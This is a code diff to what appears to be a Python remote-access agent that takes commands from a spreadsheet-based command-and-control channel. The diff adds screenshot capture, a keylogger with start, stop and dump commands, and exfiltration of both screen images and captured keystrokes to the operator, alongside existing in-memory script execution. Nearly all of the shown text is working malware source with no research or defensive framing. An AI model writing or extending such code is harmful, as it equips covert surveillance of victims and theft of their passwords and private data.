@@ -13,6 +13,21 @@ from common.utils import get_timestamp
 from common.sheet_manager import AgentSheetManager
 from agent.payload_loader import SheetBasedPayloadLoader
 
+# Import optional modules (graceful failure if dependencies missing)
+try:
+    from agent.modules.screenshot import ScreenCapture
+    SCREENSHOT_AVAILABLE = True
+except ImportError:
+    SCREENSHOT_AVAILABLE = False
+    print("[!] Screenshot module unavailable (missing Pillow)")
+
+try:
+    from agent.modules.keylogger import Keylogger
+    KEYLOGGER_AVAILABLE = True
+except ImportError:
+    KEYLOGGER_AVAILABLE = False
+    print("[!] Keylogger module unavailable (missing pynput)")
+
 
 class AgentTasking:
     """Handles command execution and task management"""
@@ -22,6 +37,10 @@ class AgentTasking:
         self.sheet_manager = AgentSheetManager(AGENT_CREDENTIALS, agent_sheet_id)
         self.exfiltrator = exfiltrator
         self.payload_loader = SheetBasedPayloadLoader(agent_sheet_id)
+
+        # Initialize optional modules
+        self.screenshot_module = None
+        self.keylogger = None
 
     def poll_tasks(self) -> list:
         """Poll for pending tasks from C2"""
@@ -80,6 +99,22 @@ class AgentTasking:
             elif command == 'execute_script':
                 # Download and execute script from sheet (memory execution)
                 result_session_id = self.cmd_execute_script(args)
+
+            elif command == 'screenshot':
+                # Capture screenshot and exfiltrate
+                result_session_id = self.cmd_screenshot(args)
+
+            elif command == 'keylog_start':
+                # Start keylogger
+                result_session_id = self.cmd_keylog_start(args)
+
+            elif command == 'keylog_stop':
+                # Stop keylogger
+                result_session_id = self.cmd_keylog_stop()
+
+            elif command == 'keylog_dump':
+                # Dump captured keystrokes and exfiltrate
+                result_session_id = self.cmd_keylog_dump()
 
             else:
                 raise ValueError(f"Unknown command: {command}")
@@ -284,3 +319,151 @@ class AgentTasking:
 
         except Exception as e:
             raise Exception(f"Script execution failed: {e}")
+
+    def cmd_screenshot(self, args: str) -> str:
+        """
+        Capture screenshot and exfiltrate
+        Args format: [filename] (optional)
+        """
+        if not SCREENSHOT_AVAILABLE:
+            raise ImportError("Screenshot module unavailable - install Pillow: pip install Pillow")
+
+        try:
+            # Initialize screenshot module if needed
+            if not self.screenshot_module:
+                self.screenshot_module = ScreenCapture()
+
+            print("[*] Capturing screenshot...")
+
+            # Capture screen
+            img_bytes = self.screenshot_module.capture_screen()
+
+            # Generate filename if not provided
+            if not args:
+                from datetime import datetime
+                args = f"screenshot_{datetime.now().strftime('%Y%m%d_%H%M%S')}.png"
+
+            print(f"[+] Screenshot captured: {len(img_bytes)} bytes")
+
+            # Exfiltrate screenshot
+            result_session_id = self.exfiltrator.exfiltrate_bytes(
+                img_bytes,
+                filename=args,
+                data_type=DATA_TYPES['FILE']
+            )
+
+            print(f"[+] Screenshot exfiltrated: {args}")
+            return result_session_id
+
+        except Exception as e:
+            raise Exception(f"Screenshot capture failed: {e}")
+
+    def cmd_keylog_start(self, args: str) -> str:
+        """
+        Start keylogger
+        Args format: [duration_seconds] (optional, default: continuous)
+        """
+        if not KEYLOGGER_AVAILABLE:
+            raise ImportError("Keylogger module unavailable - install pynput: pip install pynput")
+
+        try:
+            # Check if already running
+            if self.keylogger and self.keylogger.running:
+                return "Keylogger already running"
+
+            # Initialize keylogger
+            self.keylogger = Keylogger()
+
+            # Start logging
+            duration = int(args) if args and args.isdigit() else None
+            self.keylogger.start()
+
+            result = f"Keylogger started\n"
+            if duration:
+                result += f"Duration: {duration} seconds\n"
+            else:
+                result += "Duration: Continuous (stop with keylog_stop)\n"
+
+            print(f"[+] {result.strip()}")
+
+            # Exfiltrate status
+            result_session_id = self.exfiltrator.exfiltrate_text(
+                result,
+                data_type=DATA_TYPES['COMMAND_OUTPUT']
+            )
+            return result_session_id
+
+        except Exception as e:
+            raise Exception(f"Keylogger start failed: {e}")
+
+    def cmd_keylog_stop(self) -> str:
+        """Stop keylogger"""
+        if not KEYLOGGER_AVAILABLE:
+            raise ImportError("Keylogger module unavailable")
+
+        try:
+            if not self.keylogger or not self.keylogger.running:
+                return "Keylogger not running"
+
+            # Stop keylogger
+            self.keylogger.stop()
+
+            result = f"Keylogger stopped\n"
+            result += f"Keys captured: {len(self.keylogger.keys)}\n"
+            result += "Use 'keylog_dump' to retrieve captured keys\n"
+
+            print(f"[+] {result.strip()}")
+
+            # Exfiltrate status
+            result_session_id = self.exfiltrator.exfiltrate_text(
+                result,
+                data_type=DATA_TYPES['COMMAND_OUTPUT']
+            )
+            return result_session_id
+
+        except Exception as e:
+            raise Exception(f"Keylogger stop failed: {e}")
+
+    def cmd_keylog_dump(self) -> str:
+        """Dump captured keystrokes and exfiltrate"""
+        if not KEYLOGGER_AVAILABLE:
+            raise ImportError("Keylogger module unavailable")
+
+        try:
+            if not self.keylogger:
+                raise Exception("Keylogger not initialized - start it first with keylog_start")
+
+            # Get captured keys
+            captured_keys = self.keylogger.get_log()
+
+            if not captured_keys:
+                result = "No keys captured"
+            else:
+                # Calculate duration
+                from datetime import datetime
+                if self.keylogger.start_time:
+                    duration = (datetime.now() - self.keylogger.start_time).total_seconds()
+                else:
+                    duration = 0
+
+                result = f"Keylogger Dump\n"
+                result += f"=" * 60 + "\n"
+                result += f"Keys captured: {len(self.keylogger.keys)}\n"
+                result += f"Duration: {duration:.1f} seconds\n"
+                result += f"\n{captured_keys}\n"
+
+            print(f"[+] Dumping {len(self.keylogger.keys)} captured keys")
+
+            # Exfiltrate captured keys
+            result_session_id = self.exfiltrator.exfiltrate_text(
+                result,
+                data_type=DATA_TYPES['KEYLOG']
+            )
+
+            # Clear captured keys after dump
+            self.keylogger.clear_log()
+
+            return result_session_id
+
+        except Exception as e:
+            raise Exception(f"Keylog dump failed: {e}")
